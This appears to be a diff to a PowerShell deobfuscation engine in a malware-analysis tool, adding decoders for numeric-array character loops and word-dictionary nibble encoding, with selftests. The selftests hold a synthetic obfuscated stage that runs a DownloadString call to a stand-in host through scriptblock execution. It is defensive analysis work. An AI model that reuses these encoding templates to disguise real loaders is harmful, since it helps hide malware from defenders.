@@ -3056,8 +3056,66 @@ def _psf_dead_stores(text: str, names: set[str]) -> str:
     return text
 
 
+# --- numeric-array character loops ----------------------------------------------------
+# $a=@(-19414,...);$s='';for($i=0;$i -lt $a.Length;$i++){$s+=[char]([int64]$a[$i]+19497)}
+# folds to $s='...' (any names, + / - / -bxor offset, optional integer cast, Length/Count).
+
+_PS_NUMLOOP_RX = re.compile(
+    r"(?is)\$(?P<arr>\w{1,64})\s*=\s*(?:\[(?:int|int32|int64|long|object)\[\]\]\s*)?@?\(\s*"
+    r"(?P<nums>-?\d{1,12}(?:\s*,\s*-?\d{1,12}){0,8191})\s*\)\s*(?:;|\r?\n)\s*"
+    r"\$(?P<out>\w{1,64})\s*=\s*(?:''|\"\")\s*(?:;|\r?\n)\s*"
+    r"for\s*\(\s*\$(?P<i>\w{1,64})\s*=\s*0\s*;\s*\$(?P=i)\s*-lt\s*\$(?P=arr)\.(?:Length|Count)\s*;\s*"
+    r"\$(?P=i)\s*\+\+\s*\)\s*\{\s*"
+    r"\$(?P=out)\s*(?:\+=|=\s*\$(?P=out)\s*\+)\s*\[char\]\s*\(\s*\(?\s*"
+    r"(?:\[(?:int|int32|int64|long|double|decimal)\]\s*)?\$(?P=arr)\s*\[\s*\$(?P=i)\s*\]\s*\)?\s*"
+    r"(?P<op>[+-]|-bxor)\s*\(?\s*(?P<k>-?\d{1,12})\s*\)?\s*\)\s*;?\s*\}\s*;?")
+
+
+def _ps_numloop_decode(nums: str, op: str, k: int) -> str | None:
+    """Decode the char codes of one numeric-array loop (None when not a valid string)."""
+    out = []
+    for v in _PS_SEP_RX.split(nums.strip()):
+        n = int(v)
+        c = n + k if op == "+" else n - k if op == "-" else n ^ k
+        if not 0 <= c <= 0x10FFFF or 0xD800 <= c <= 0xDFFF:
+            return None
+        out.append(chr(c))
+    return "".join(out)
+
+
+def _ps_p_numloop(st: _PsState) -> int:
+    """Constant-fold numeric-array ``[char]`` accumulation loops into string literals."""
+    text = st.text
+    if "[char]" not in text.lower():
+        return 0
+    toks: _PsToks | None = None
+    pieces: list[str] = []
+    last = n = 0
+    for m in _PS_NUMLOOP_RX.finditer(text[: LIMITS["max_regex_input"]]):
+        if toks is None:
+            toks = _PsToks(text)
+        if toks.kind_at(m.start()) != "code" or not toks.span_ok(m.start(), m.end()):
+            continue
+        dec = _ps_numloop_decode(m.group("nums"), m.group("op").lower(), int(m.group("k")))
+        if dec is None or printable_ratio(dec) < 0.8:
+            continue
+        arr = m.group("arr")
+        rest = text[:m.start()] + text[m.end():]
+        keep_arr = re.search(r"(?i)\$" + re.escape(arr) + r"(?!\w)", rest) is not None
+        rep = (f"${arr}=@({m.group('nums')});" if keep_arr else "") + f"${m.group('out')}={_ps_q(dec)};"
+        pieces.append(text[last:m.start()])
+        pieces.append(rep)
+        last = m.end()
+        n += 1
+    if n:
+        pieces.append(text[last:])
+        st.text = "".join(pieces)
+        st.tech("Numeric-array character loop")
+    return n
+
+
 _PS_PASSES: list[Callable[[_PsState], int]] = [
-    _ps_p_backtick, _ps_p_enc, _ps_p_cmdline, _ps_p_autovars, _ps_p_cmdlookup, _ps_p_varsubst,
+    _ps_p_backtick, _ps_p_enc, _ps_p_cmdline, _ps_p_autovars, _ps_p_cmdlookup, _ps_p_numloop, _ps_p_varsubst,
     _ps_p_fold, _ps_p_char, _ps_p_foreach, _ps_p_index, _ps_p_split, _ps_p_format, _ps_p_concat,
     _ps_p_replace, _ps_p_join, _ps_p_reverse, _ps_p_securestring, _ps_p_gzip, _ps_p_b64,
     _ps_p_parens, _ps_p_alias, _ps_p_invoke, _ps_p_iex, _ps_p_case,
@@ -3696,3 +3754,176 @@ def _st_ps_b64_getstring() -> None:
         assert kids and kids[0].data.decode() == inner and kids[0].lang == "powershell", kids
     finally:
         ctx.cleanup()
+
+
+# --- word-dictionary (nibble / byte) encoding ---------------------------------------------
+# $D='w0 w1 ... w15'; $P='w3 w9 w0 ...'; byte[i/2] = (IndexOf(D, P[i]) -shl 4) -bor IndexOf(D, P[i+1])
+# (16 words: one word per nibble; 256 words: one word per byte), then Encoding.GetString and
+# ScriptBlock::Create / iex.  Structure based: no identifier or word list is assumed.
+
+_PS_WD_ARR = re.compile(r"@?\(\s*(?:['\"][^'\"\s]{1,40}['\"]\s*,\s*){15,255}['\"][^'\"\s]{1,40}['\"]\s*\)")
+_PS_WD_MAX_PAYLOAD = 32 * 1024 * 1024
+_PS_WD_EXEC = re.compile(r"(?i)scriptblock|invoke-expression|\biex\b|CreateDelegate|\.Invoke\(|&\s*\$")
+
+
+def _ps_wd_literals(text: str) -> list[str]:
+    """Constant values of every string literal token in ``text`` (quote-aware scan)."""
+    out = []
+    for kind, a, b in _ps_scan(text):
+        if kind in ("sq", "dq", "hsq", "hdq") and b - a >= 5:
+            v = _ps_strval(text[a:b])
+            if v is not None:
+                out.append(v)
+    return out
+
+
+def _ps_wd_dicts(text: str, lits: list[str]) -> list[list[str]]:
+    """Candidate word dictionaries: literals / arrays of exactly 16 or 256 distinct words."""
+    out: list[list[str]] = []
+    for body in lits:
+        if len(body) > 256 * 42:
+            continue
+        words = body.split()
+        if len(words) in (16, 256) and len(set(words)) == len(words) and words not in out:
+            out.append(words)
+    for m in _PS_WD_ARR.finditer(text):
+        words = re.findall(r"['\"]([^'\"\s]{1,40})['\"]", m.group(0))
+        if len(words) in (16, 256) and len(set(words)) == len(words) and words not in out:
+            out.append(words)
+    return out[:16]
+
+
+def _ps_wd_text(data: bytes) -> str | None:
+    """Bytes as script text (UTF-8 / UTF-16) when they look like text, else None."""
+    if data[:2] in (b"\xff\xfe", b"\xfe\xff") or (len(data) > 8 and data[1:64:2].count(0) > 24):
+        enc = "utf-16-be" if data[:2] == b"\xfe\xff" else "utf-16-le"
+        txt = data.decode(enc, "replace").lstrip("\ufeff")
+    else:
+        txt = data.decode("utf-8", "replace").lstrip("\ufeff")
+    return txt if txt.strip() and printable_ratio(txt[:8192]) >= 0.85 else None
+
+
+def ps_word_dict_decode(text: str) -> list[tuple[bytes, int]]:
+    """Decode word-dictionary encoded literals in ``text``: list of (bytes, dictionary size).
+
+    Fires only when at least 95 % of a large literal's tokens belong to one
+    16- or 256-word dictionary literal in the same script.
+    """
+    body = text[: LIMITS["max_regex_input"]]
+    if len(body) < 256:
+        return []
+    lits = _ps_wd_literals(body)
+    dicts = _ps_wd_dicts(body, lits)
+    if not dicts:
+        return []
+    results: list[tuple[bytes, int]] = []
+    for lit in lits:
+        if len(lit) < 200 or len(lit) > _PS_WD_MAX_PAYLOAD:
+            continue
+        toks = lit.split()
+        if len(toks) < 32:
+            continue
+        for words in dicts:
+            if toks == words:
+                continue
+            index = {w: i for i, w in enumerate(words)}
+            hits = sum(1 for t in toks if t in index)
+            if hits < 0.95 * len(toks):
+                continue
+            idx = [index[t] for t in toks if t in index]
+            if len(words) == 256:
+                cands = [bytes(idx)]
+            else:
+                pairs = len(idx) // 2
+                hi = bytes((idx[2 * j] << 4) | idx[2 * j + 1] for j in range(pairs))
+                lo = bytes((idx[2 * j + 1] << 4) | idx[2 * j] for j in range(pairs))
+                cands = [hi, lo]
+            best = next((c for c in cands if _ps_wd_text(c) is not None or c[:2] == b"MZ"), cands[0])
+            results.append((best, len(words)))
+            break
+        if len(results) >= 4:
+            break
+    return results
+
+
+@engine("ps-word-dict", "python", ["powershell"], priority=24)
+def _eng_ps_word_dict(ctx: AnalysisContext, layer: Layer) -> list[Child] | None:
+    """Word-dictionary nibble/byte encoded stages: decode the word literal offline."""
+    text = layer.text
+    if len(text) < 256 or len(text) > LIMITS["max_regex_input"] or "indexof" not in text.lower():
+        return None
+    kids: list[Child] = []
+    runs = bool(_PS_WD_EXEC.search(text))
+    for data, size in ps_word_dict_decode(text):
+        tech = "Word-dictionary %s encoding (%d words)" % ("nibble" if size == 16 else "byte", size)
+        txt = _ps_wd_text(data)
+        if txt is not None:
+            note = "decoded stage is executed via ScriptBlock/Invoke" if runs else ""
+            kids.append(Child(txt.encode("utf-8"), tech, "ps-word-dict", kind="script",
+                              lang="powershell" if runs or re.search(r"\$\w+\s*=", txt) else None,
+                              source=layer.label(), note=note,
+                              meta={"techniques": [tech], "dynamic_exec": runs}))
+        else:
+            kids.append(Child(data, tech, "ps-word-dict", is_payload=True, name="word_dict_payload.bin",
+                              kind="pe" if data[:2] == b"MZ" else None, source=layer.label()))
+    return kids or None
+
+
+def _ps_wd_encode(code: str, words: list[str]) -> str:
+    """Encode ``code`` (UTF-8) as a space separated nibble word list (selftest helper)."""
+    out = []
+    for b in code.encode("utf-8"):
+        out += [words[b >> 4], words[b & 15]]
+    return " ".join(out)
+
+
+def _ps_numloop_encode(var: str, s: str, k: int) -> str:
+    """``$var`` built by a numeric-array char loop with offset ``k`` (selftest helper)."""
+    nums = ",".join(str(ord(c) - k) for c in s)
+    return (f"$a{var}=@({nums});${var}='';for($q=0;$q -lt $a{var}.Length;$q++)"
+            f"{{${var}+=[char]([int64]$a{var}[$q]+{k});}};")
+
+
+@selftest("ps numeric-array char loops fold and inline (+/-/bxor, any names)", "scripts")
+def _st_ps_numloop() -> None:
+    code = _ps_numloop_encode("cmd", "Write-Host", 19497) + "\n& $cmd 'hello'\n"
+    st = ps_simplify_run(code)
+    assert "Write-Host 'hello'" in st.text or "Write-Host \"hello\"" in st.text, st.text
+    assert "Numeric-array character loop" in st.techniques, st.techniques
+    neg = "$b=@(120,105);$t = \"\";for ($j = 0; $j -lt $b.Count; $j++) { $t += [char]($b[$j] - 1) }\nWrite-Host $t"
+    assert "Write-Host 'wh'" in ps_simplify_run(neg).text
+    xr = "$c=@(%s);$u='';for($n=0;$n -lt $c.Length;$n++){$u+=[char]([int]$c[$n] -bxor 7)};$u" % ",".join(
+        str(ord(ch) ^ 7) for ch in "https://example.test/x")
+    assert "'https://example.test/x'" in ps_simplify_run(xr).text
+    # an array that does not decode to text is left alone
+    bad = "$c=@(1,2,3);$u='';for($n=0;$n -lt $c.Length;$n++){$u+=[char]($c[$n]+0)};$u"
+    assert "Numeric-array character loop" not in ps_simplify_run(bad).techniques
+
+
+@selftest("ps word-dictionary nibble encoding decodes to a child PowerShell stage", "scripts")
+def _st_ps_word_dict() -> None:
+    words = ("amber basil cedar delta ember fable gamut harbor iris jasper koala lumen "
+             "maple nectar onyx pearl").split()
+    inner = _ps_numloop_encode("w", "Write-Host", 977) + "\n& $w \"hello\"\n(New-Object Net.WebClient).DownloadString('https://login.example.test/a')\n"
+    ps = ("$d='%s'\n$p='%s'\n$dw=$d.Split(' ',[System.StringSplitOptions]::RemoveEmptyEntries)\n"
+          "$pw=$p.Split(' ',[System.StringSplitOptions]::RemoveEmptyEntries)\n$e2=2;$e4=4\n"
+          "$b=New-Object Byte[] ($pw.Length/$e2)\nfor($i=0;$i -lt $pw.Length;$i+=$e2){$h=[Array]::IndexOf($dw,$pw[$i])\n"
+          "$l=[Array]::IndexOf($dw,$pw[$i+1]);$b[$i/$e2]=($h -shl $e4) -bor $l}\n"
+          "$t=[System.Text.Encoding]::UTF8.GetString($b)\n& ([scriptblock]::Create($t))\n") % (
+        " ".join(words), _ps_wd_encode(inner, words))
+    got = ps_word_dict_decode(ps)
+    assert got and got[0] == (inner.encode(), 16), got
+    ctx = AnalysisContext(ps.encode(), "w.ps1")
+    try:
+        lyr = ctx.add_layer(ps.encode())
+        lyr.kind, lyr.lang = "script", "powershell"
+        kids = _eng_ps_word_dict(ctx, lyr)
+        assert kids and kids[0].lang == "powershell" and kids[0].data == inner.encode(), kids
+        st = ps_simplify_run(kids[0].data.decode())
+        assert "Write-Host \"hello\"" in st.text and "login.example.test" in st.text, st.text
+    finally:
+        ctx.cleanup()
+    # < 95 % dictionary coverage: nothing
+    noisy = ps.replace(_ps_wd_encode(inner, words), _ps_wd_encode(inner, words) + " zz" * 400)
+    assert ps_word_dict_decode(noisy) == []
+    assert ps_word_dict_decode("$x='a b c d e f g h i j k l m n o p'\n" + "Write-Host hi\n" * 40) == []
